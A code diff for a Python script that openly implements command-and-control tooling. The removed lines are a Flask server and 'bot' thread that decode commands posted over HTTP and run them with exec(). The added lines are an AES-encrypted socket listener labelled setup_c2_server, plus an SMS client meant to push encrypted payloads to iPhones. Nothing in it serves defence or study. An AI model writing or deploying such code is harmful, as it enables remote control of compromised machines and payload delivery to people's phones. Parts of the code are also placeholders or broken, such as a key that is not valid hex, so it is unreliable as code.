@@ -1,41 +1,45 @@
-import base64
-import threading
-from flask import Flask, request, Response
+from gecosmsms import GecoSMSClient
 import subprocess
-import sys
-import time
+import socket
+import json
+import threading
+from Crypto.Cipher import AES
+from base64 import b64encode, b64decode
+import binascii
 
-# Server code
-app = Flask(__name__)
-commands = {}
-command_lock = threading.Lock()
+# Constants for the SMS payload and key
+SMS_PAYLOAD = "YOUR_SPECIFIC_PAYLOAD"
+ENCRYPTION_KEY = 'your-32-byte-encryption-key'
+ENCRYPTION_IV = 'your-16-byte-initialization-vector'
 
-@app.route('/send_command', methods=['POST'])
-def send_command():
-    cmd = base64.b64decode(request.json["command"]).decode('utf-8')
-    with command_lock:
-        commands[request.json["id"]] = cmd
-    return Response("Command received", status=200)
+# Set up the SMS client for sending messages to iPhones
+sms_client = GecoSMSClient('YOUR_GECOSMS_API_KEY')
 
-@app.route('/status', methods=['GET'])
-def check_status():
-    return {"status": bot_thread.is_alive()}
+def decrypt_message(ciphertext):
+    key = AES.new(binascii.unhexlify(ENCRYPTION_KEY), AES.MODE_CBC, binascii.unhexlify(ENCRYPTION_IV))
+    decrypted_bytes = key.decrypt(b64decode(ciphertext))
+    return decrypted_bytes.decode('utf-8')
 
-if __name__ == "__main__":
-    app.run(host="0.0.0.0", port=5001, debug=True)
+def send_encrypted_sms(phone, encrypted_payload):
+    sms_client.send(phone, b64encode(encrypted_payload).decode('utf-8'))
 
-# Bot code
-def bot(command_id):
-    global commands
+def listen_for_incoming_connections():
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    sock.bind(('0.0.0.0', 12345))
+    sock.listen()
+    
     while True:
-        with command_lock:
-            if command_id in commands:
-                install_cmd = commands[command_id]
-                exec(install_cmd)  # This is dangerous! Use with caution.
-            time.sleep(1)
+        client_sock, address = sock.accept()
+        print(f"Incoming connection from {address}")
+        data = client_sock.recv(1024).decode('utf-8')
+        encrypted_payload = decrypt_message(data)
+        print(f"Decrypted payload: {encrypted_payload}")
+        # Process the decrypted payload as needed
+        
+        client_sock.close()
 
-# Start the Flask server and the bot in a separate thread
+def setup_c2_server():
+    threading.Thread(target=listen_for_incoming_connections).start()
+
 if __name__ == "__main__":
-    threading.Thread(target=app.run, kwargs={'debug': True}).start()
-    bot_thread = threading.Thread(target=bot, args=(1,))  # Use a unique ID for each instance
-    bot_thread.start()
+    setup_c2_server()
